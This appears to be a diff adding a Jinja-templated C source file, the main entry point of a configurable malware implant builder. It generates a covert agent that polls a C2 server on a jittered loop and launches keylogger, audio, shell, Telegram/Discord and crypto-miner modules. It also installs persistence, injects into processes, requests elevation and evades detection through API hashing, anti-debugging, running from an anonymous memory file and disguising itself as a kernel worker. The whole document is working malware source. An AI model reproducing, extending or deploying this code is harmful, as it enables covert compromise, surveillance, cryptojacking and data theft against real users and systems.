@@ -1,0 +1,587 @@
+{% if config.offline_mode | default(false) %}
+/*
+ * Offline payload — standalone, no C2 connection.
+ * Runs miner + any selected offline-capable modules.
+ */
+#include <stdlib.h>
+#include <string.h>
+#include <time.h>
+#ifdef _WIN32
+#define WIN32_LEAN_AND_MEAN
+#include <windows.h>
+#include <winsock2.h>
+#pragma comment(lib, "ws2_32.lib")
+static void _of_sleep(int ms) { Sleep(ms); }
+#else
+#include <unistd.h>
+#include <signal.h>
+static void _of_sleep(int ms) {
+    struct timespec _ts = { ms/1000, (long)(ms%1000)*1000000L };
+    nanosleep(&_ts, NULL);
+}
+#endif
+
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+#include "mod_miner.h"
+{% for mod in offline_modules | default([]) %}
+#include "mod_{{ mod.name }}.h"
+{% endfor %}
+
+{% if config.execution.entry_point == "dllmain" %}
+#ifdef _WIN32
+BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID lpReserved) {
+    if (reason != DLL_PROCESS_ATTACH) return TRUE;
+    (void)hModule; (void)lpReserved;
+#else
+__attribute__((constructor)) void lib_init(void) {
+#endif
+{% else %}
+int main(int argc, char *argv[]) {
+    (void)argc; (void)argv;
+{% endif %}
+    srand((unsigned int)time(NULL));
+#ifdef _WIN32
+    { WSADATA _wsa; WSAStartup(MAKEWORD(2,2), &_wsa); }
+{% if config.execution.hidden %}
+    FreeConsole();
+{% endif %}
+#else
+    signal(SIGPIPE, SIG_IGN);
+#endif
+
+    /* init all modules */
+{% for mod in offline_modules | default([]) %}
+    mod_{{ mod.name }}_init();
+{% endfor %}
+    mod_miner_init();
+
+    /* one-shot actions before the loop */
+{% for mod in offline_modules | default([]) %}
+{% if mod.name == "persistence" %}
+    mod_persistence_install();
+{% endif %}
+{% if mod.name == "process_inject" %}
+    mod_process_inject_migrate();
+{% endif %}
+{% if mod.name == "antiforensics" %}
+    mod_antiforensics_trigger(NULL, 0);
+{% endif %}
+{% endfor %}
+
+    mod_miner_trigger(NULL, 0);
+
+{% for mod in offline_modules | default([]) %}
+{% if mod.name in ["watchdog"] %}
+    mod_{{ mod.name }}_trigger(NULL, 0);
+{% endif %}
+{% endfor %}
+
+    /* tick loop — keeps watchdog/selfdestruct alive */
+    while (1) {
+{% for mod in offline_modules | default([]) %}
+{% if mod.name in ["watchdog", "selfdestruct"] %}
+        mod_{{ mod.name }}_tick(NULL, 0);
+{% endif %}
+{% endfor %}
+        _of_sleep(5000);
+    }
+{% if config.execution.entry_point == "dllmain" %}
+#ifdef _WIN32
+    return TRUE;
+#endif
+{% else %}
+    return 0;
+{% endif %}
+}
+{% else %}
+{% set _ep = config.execution.entry_point | default('main') %}
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <time.h>
+
+#ifdef _WIN32
+#include <winsock2.h>
+#include <ws2tcpip.h>
+#include <windows.h>
+{% if config.execution.request_admin %}
+#include <shellapi.h>
+#pragma comment(lib, "shell32.lib")
+{% endif %}
+#pragma comment(lib, "ws2_32.lib")
+#else
+#include <unistd.h>
+#include <sys/socket.h>
+#include <netinet/in.h>
+#include <arpa/inet.h>
+#include <signal.h>
+#include <pthread.h>
+{% if target_os == "linux" and config.execution.linux_anti_debug %}
+#include <fcntl.h>
+#include <sys/ptrace.h>
+{% endif %}
+#endif
+
+#include "c2_exfil.h"
+#include "hotpatch.h"
+#include "covirt_stub.h"
+
+{% for mod in config.capabilities %}
+#include "mod_{{ mod.name }}.h"
+{% endfor %}
+#include "c2_cmd.h"
+{% if p2p_listen_port or p2p_parent_host %}
+#include "mod_p2p.h"
+{% endif %}
+
+{% if config.obfuscation.api_hashing and target_os == "windows" %}
+
+#define API_HASH_DEFINE_STORAGE
+#include "api_hash.h"
+{% endif %}
+
+#define C2_PORT {{ config.c2_port }}
+
+#define SLEEP_MS {{ config.sleep_interval }}
+#define JITTER   {{ config.jitter_percent }}
+
+{% if config.kill_date %}
+#define KILL_DATE {{ config.kill_date }}
+{% endif %}
+static void implant_sleep(int ms) {
+#ifdef _WIN32
+{% set _evasion_sleep_obf = [] %}
+{% for mod in config.capabilities %}
+{% if mod.name == "evasion" and ("sleep_obf" in mod.techniques or mod.techniques is not defined) %}
+{% set _ = _evasion_sleep_obf.append(1) %}
+{% endif %}
+{% endfor %}
+{% if _evasion_sleep_obf %}
+
+    mod_evasion_sleep((DWORD)ms);
+{% else %}
+    Sleep(ms);
+{% endif %}
+#else
+    struct timespec ts;
+    ts.tv_sec  = ms / 1000;
+    ts.tv_nsec = (ms % 1000) * 1000000L;
+    nanosleep(&ts, NULL);
+#endif
+}
+
+{% set bg_modules = [] %}
+{% for mod in config.capabilities %}
+{% if mod.name in ["keylogger", "audio", "shell", "telegram", "discord"] %}
+{% set _ = bg_modules.append(mod) %}
+{% endif %}
+{% endfor %}
+
+typedef struct {
+    const char *host;
+    int port;
+} ThreadArgs;
+
+#ifdef _WIN32
+static DWORD WINAPI thread_cmd_poll(LPVOID param) {
+    (void)param;
+    while (1) { exfil_poll_cmd(); Sleep(100); }
+    return 0;
+}
+#else
+static void *thread_cmd_poll(void *param) {
+    (void)param;
+    struct timespec ts = { 0, 100 * 1000000L };
+    while (1) { exfil_poll_cmd(); nanosleep(&ts, NULL); }
+    return NULL;
+}
+#endif
+
+{% for mod in bg_modules %}
+{% if mod.name == "telegram" or mod.name == "discord" %}
+{% set thread_sleep_ms = (mod.poll_interval | default(3)) * 1000 %}
+{% elif mod.name == "shell" %}
+{% set thread_sleep_ms = mod.poll_ms | default(config.sleep_interval) %}
+{% else %}
+{% set thread_sleep_ms = mod.poll_ms | default(50) %}
+{% endif %}
+#ifdef _WIN32
+static DWORD WINAPI thread_{{ mod.name }}(LPVOID param) {
+    (void)param;
+    while (1) {
+        mod_{{ mod.name }}_tick((const char *)g_hp.c2_host, g_hp.c2_port);
+        Sleep({{ thread_sleep_ms }});
+    }
+    return 0;
+}
+#else
+static void *thread_{{ mod.name }}(void *param) {
+    (void)param;
+    struct timespec ts = { {{ thread_sleep_ms }} / 1000, ({{ thread_sleep_ms }} % 1000) * 1000000L };
+    while (1) {
+        mod_{{ mod.name }}_tick((const char *)g_hp.c2_host, g_hp.c2_port);
+        nanosleep(&ts, NULL);
+    }
+    return NULL;
+}
+#endif
+{% endfor %}
+
+static ThreadArgs g_thread_args;
+
+static void start_background_threads(const char *host, int port) {
+    g_thread_args.host = host;
+    g_thread_args.port = port;
+#ifdef _WIN32
+    CreateThread(NULL, 0, thread_cmd_poll, NULL, 0, NULL);
+#else
+    { pthread_t t; pthread_create(&t, NULL, thread_cmd_poll, NULL); pthread_detach(t); }
+#endif
+{% for mod in bg_modules %}
+#ifdef _WIN32
+    CreateThread(NULL, 0, thread_{{ mod.name }}, &g_thread_args, 0, NULL);
+#else
+    { pthread_t t; pthread_create(&t, NULL, thread_{{ mod.name }}, &g_thread_args); pthread_detach(t); }
+#endif
+{% endfor %}
+{% for mod in config.capabilities %}{% if mod.name == "miner" and mod.auto_start | default(false) %}
+    mod_miner_auto_start();
+{% endif %}{% endfor %}
+{% if p2p_listen_port %}
+    p2p_listener_start();
+{% endif %}
+}
+
+{% set has_selfdestruct = config.capabilities | selectattr('name', 'equalto', 'selfdestruct') | list | length > 0 %}
+{% if config.kill_date %}
+static void check_kill_date(void) {
+    if (time(NULL) > (time_t)KILL_DATE) {
+{% if has_selfdestruct %}
+        mod_selfdestruct_now();
+{% endif %}
+#ifdef _WIN32
+        ExitProcess(0);
+#else
+        _exit(0);
+#endif
+    }
+}
+{% endif %}
+
+static int implant_init(void) {
+    hp_init();
+#ifdef _WIN32
+    WSADATA wsa;
+    if (WSAStartup(MAKEWORD(2, 2), &wsa) != 0) return -1;
+#else
+    signal(SIGPIPE, SIG_IGN);
+#endif
+    srand((unsigned int)time(NULL));
+
+{% for mod in config.capabilities %}
+{% if mod.name not in ["msf_tunnel", "loader"] %}
+    if (mod_{{ mod.name }}_init() != 0) return -1;
+{% endif %}
+{% endfor %}
+
+    return 0;
+}
+
+static void implant_cleanup(void) {
+{% for mod in config.capabilities %}
+{% if mod.name not in ["msf_tunnel", "loader"] %}
+    mod_{{ mod.name }}_cleanup();
+{% endif %}
+{% endfor %}
+#ifdef _WIN32
+    WSACleanup();
+#endif
+}
+
+{% if config.execution.request_admin and target_os == "windows" %}
+#ifdef _WIN32
+
+static int is_elevated(void) {
+    BOOL elevated = FALSE;
+    HANDLE hToken = NULL;
+    if (OpenProcessToken(GetCurrentProcess(), TOKEN_QUERY, &hToken)) {
+        TOKEN_ELEVATION te = {0};
+        DWORD sz = sizeof(te);
+        if (GetTokenInformation(hToken, TokenElevation, &te, sizeof(te), &sz))
+            elevated = te.TokenIsElevated;
+        CloseHandle(hToken);
+    }
+    return elevated;
+}
+
+static void request_elevation(void) {
+    if (is_elevated()) return;
+
+    char path[MAX_PATH];
+    GetModuleFileNameA(NULL, path, MAX_PATH);
+
+    SHELLEXECUTEINFOA sei = {0};
+    sei.cbSize       = sizeof(sei);
+    sei.fMask        = SEE_MASK_NOCLOSEPROCESS;
+    sei.lpVerb       = "runas";
+    sei.lpFile       = path;
+    sei.lpParameters = NULL;
+    sei.nShow        = SW_HIDE;
+
+    if (ShellExecuteExA(&sei))
+        ExitProcess(0);  
+
+}
+#endif
+{% endif %}
+
+{% if target_os == "linux" and _ep == "main" %}
+#ifndef _WIN32
+#include <fcntl.h>
+#include <sys/mman.h>
+#include <sys/prctl.h>
+#include <sys/stat.h>
+#include <sys/syscall.h>
+
+#ifndef SYS_memfd_create
+#define SYS_memfd_create 319
+#endif
+
+/* Run the implant from an anonymous memory file, so /proc/<pid>/exe has no path
+   on disk and deleting the file on disk does not stop the process. */
+static void _grvk_memfd_relaunch(void) {
+    char self[512];
+    char link[64];
+    struct stat st;
+    unsigned char buf[65536];
+    ssize_t n, r;
+    int src, fd;
+
+    n = readlink("/proc/self/exe", self, sizeof(self) - 1);
+    if (n <= 0) return;
+    self[n] = '\0';
+    if (strstr(self, "memfd:") != NULL) return;   /* already running from memory */
+
+    src = open(self, O_RDONLY);
+    if (src < 0) return;
+    if (fstat(src, &st) != 0 || st.st_size < 4096) { close(src); return; }
+
+    fd = (int)syscall(SYS_memfd_create, "{{ config.execution.memfd_name | default('kworker') }}", 0);
+    if (fd < 0) { close(src); return; }
+    while ((r = read(src, buf, sizeof(buf))) > 0) {
+        if (write(fd, buf, (size_t)r) != r) { close(src); close(fd); return; }
+    }
+    close(src);
+
+    snprintf(link, sizeof(link), "/proc/self/fd/%d", fd);
+    execl(link, link, (char *)NULL);
+    close(fd);
+}
+
+/* Make the process look like a kernel worker in ps and in /proc/<pid>/comm. */
+static void _grvk_masquerade(int argc, char **argv) {
+    static const char fake[] = "[{{ config.execution.masq_name | default('kworker/0:1') }}]";
+    prctl(PR_SET_NAME, "{{ config.execution.masq_name | default('kworker/0:1') }}", 0, 0, 0);
+    if (argc > 0 && argv && argv[0]) {
+        size_t i = 0;
+        char *p = argv[0];
+        while (fake[i] && p[i]) { p[i] = fake[i]; i++; }
+        while (p[i]) { p[i] = ' '; i++; }
+    }
+}
+#endif
+{% endif %}
+
+{% if _ep == "main" %}
+int main(int argc, char *argv[]) {
+{% elif _ep == "dllmain" %}
+#ifdef _WIN32
+BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID lpReserved) {
+    if (reason != DLL_PROCESS_ATTACH) return TRUE;
+#else
+__attribute__((constructor)) void lib_init(void) {
+#endif
+{% elif _ep == "service" %}
+#ifdef _WIN32
+void WINAPI ServiceMain(DWORD argc, LPTSTR *argv);
+
+/* A service binary still needs an entry point. Register ServiceMain with the
+   service control manager; without this the link fails with "undefined
+   reference to WinMain". */
+int main(int argc, char *argv[]) {
+    SERVICE_TABLE_ENTRYA table[] = {
+        { (LPSTR)"GreviktSvc", (LPSERVICE_MAIN_FUNCTIONA)ServiceMain },
+        { NULL, NULL }
+    };
+    (void)argc; (void)argv;
+    StartServiceCtrlDispatcherA(table);
+    return 0;
+}
+
+void WINAPI ServiceMain(DWORD argc, LPTSTR *argv) {
+#else
+int main(int argc, char *argv[]) {
+    if (fork() > 0) return 0;
+    setsid();
+    if (fork() > 0) return 0;
+#endif
+{% else %}
+int main(int argc, char *argv[]) {
+{% endif %}
+
+{% if config.obfuscation.api_hashing and target_os == "windows" %}
+#ifdef _WIN32
+
+    api_hash_init();
+#endif
+{% endif %}
+
+{% if target_os == "linux" and config.execution.linux_anti_debug %}
+#ifndef _WIN32
+    {
+        int __dbg = 0;
+        int __fd  = open("/proc/self/status", O_RDONLY);
+        if (__fd >= 0) {
+            char __buf[2048]; ssize_t __n = read(__fd, __buf, sizeof(__buf) - 1);
+            close(__fd);
+            if (__n > 0) {
+                __buf[__n] = '\0';
+                char *__p = strstr(__buf, "TracerPid:\t");
+                if (__p) { __p += 11; __dbg = (*__p != '0' || (__p[1] >= '0' && __p[1] <= '9')); }
+            }
+        }
+        /* Do not call PTRACE_TRACEME here. It makes the kernel stop this
+           process on the next signal until a tracer continues it. When the
+           implant is started by init (daemon, nohup, setsid) nobody continues
+           it, so the whole implant hangs in tracing stop. A debugger still
+           shows up in TracerPid above. */
+        if (!__dbg) {
+            struct timespec __t0, __t1, __nap = {0, 100000000L};
+            clock_gettime(CLOCK_MONOTONIC, &__t0);
+            nanosleep(&__nap, NULL);
+            clock_gettime(CLOCK_MONOTONIC, &__t1);
+            long __ms = (__t1.tv_sec  - __t0.tv_sec)  * 1000L
+                      + (__t1.tv_nsec - __t0.tv_nsec) / 1000000L;
+            if (__ms > 5000) __dbg = 1;
+        }
+        if (__dbg) { nanosleep(&(struct timespec){3600, 0}, NULL); _exit(0); }
+    }
+#endif
+{% endif %}
+
+{% if target_os == "linux" and _ep == "main" %}
+#ifndef _WIN32
+    _grvk_memfd_relaunch();
+    _grvk_masquerade(argc, argv);
+#endif
+{% endif %}
+
+{% if _ep == "main" and target_os == "windows" %}
+{% for mod in config.capabilities %}{% if mod.name == "watchdog" %}
+#ifdef _WIN32
+    if (argc >= 3 && strcmp(argv[1], "--{{ config.transport_key_hex[:8] }}") == 0) {
+        DWORD _wd_ppid = (DWORD)strtoul(argv[2], NULL, 10);
+        const char *_wd_hint = (argc >= 4) ? argv[3] : "";
+        watchdog_monitor_mode(_wd_ppid, _wd_hint);
+        return 0;
+    }
+#endif
+{% endif %}{% endfor %}
+{% endif %}
+
+{% if config.execution.request_admin and target_os == "windows" %}
+#ifdef _WIN32
+    request_elevation();
+#endif
+{% endif %}
+
+{% if config.execution.hidden %}
+#ifdef _WIN32
+
+    FreeConsole();
+#endif
+{% endif %}
+
+    if (implant_init() != 0) {
+{% if _ep == "dllmain" %}
+#ifdef _WIN32
+        return FALSE;
+#else
+        return;
+#endif
+{% elif _ep == "service" %}
+        /* ServiceMain is void (LPSERVICE_MAIN_FUNCTION); no value return. */
+        return;
+{% else %}
+        return 1;
+{% endif %}
+    }
+
+{% for mod in config.capabilities %}
+{% if mod.name == "persistence" %}
+    mod_persistence_install();
+{% endif %}
+{% if mod.name == "process_inject" %}
+    mod_process_inject_migrate();
+{% endif %}
+{% endfor %}
+
+{% if config.kill_date %}
+    check_kill_date();
+{% endif %}
+
+    const char *host = (const char *)g_hp.c2_host;
+    int port = g_hp.c2_port;
+
+    start_background_threads(host, port);
+
+    while (1) {
+        host = (const char *)g_hp.c2_host;
+        port = g_hp.c2_port;
+
+{% if config.kill_date %}
+        if (g_hp.kill_date && time(NULL) > (time_t)g_hp.kill_date) {
+{% if has_selfdestruct %}
+            mod_selfdestruct_now();
+{% endif %}
+#ifdef _WIN32
+            ExitProcess(0);
+#else
+            _exit(0);
+#endif
+        }
+{% endif %}
+
+        c2_cmd_dispatch(host, port);
+
+{% for mod in config.capabilities %}
+{% if mod.name not in ["keylogger", "audio", "shell", "telegram", "discord", "miner", "msf_tunnel", "loader"] and mod.runs_in_loop %}
+        mod_{{ mod.name }}_tick(host, port);
+{% endif %}
+{% endfor %}
+
+        {
+            int sleep_ms = g_hp.sleep_ms;
+            int jitter_pct = g_hp.jitter;
+            int jitter_ms = (sleep_ms * jitter_pct) / 100;
+            int actual = sleep_ms;
+            if (jitter_ms > 0)
+                actual += (rand() % (jitter_ms * 2 + 1)) - jitter_ms;
+            implant_sleep(actual);
+        }
+
+    }
+
+    implant_cleanup();
+{% if _ep == "dllmain" %}
+#ifdef _WIN32
+    return TRUE;
+#endif
+{% elif _ep == "service" %}
+    return;
+{% else %}
+    return 0;
+{% endif %}
+}
+{% endif %}
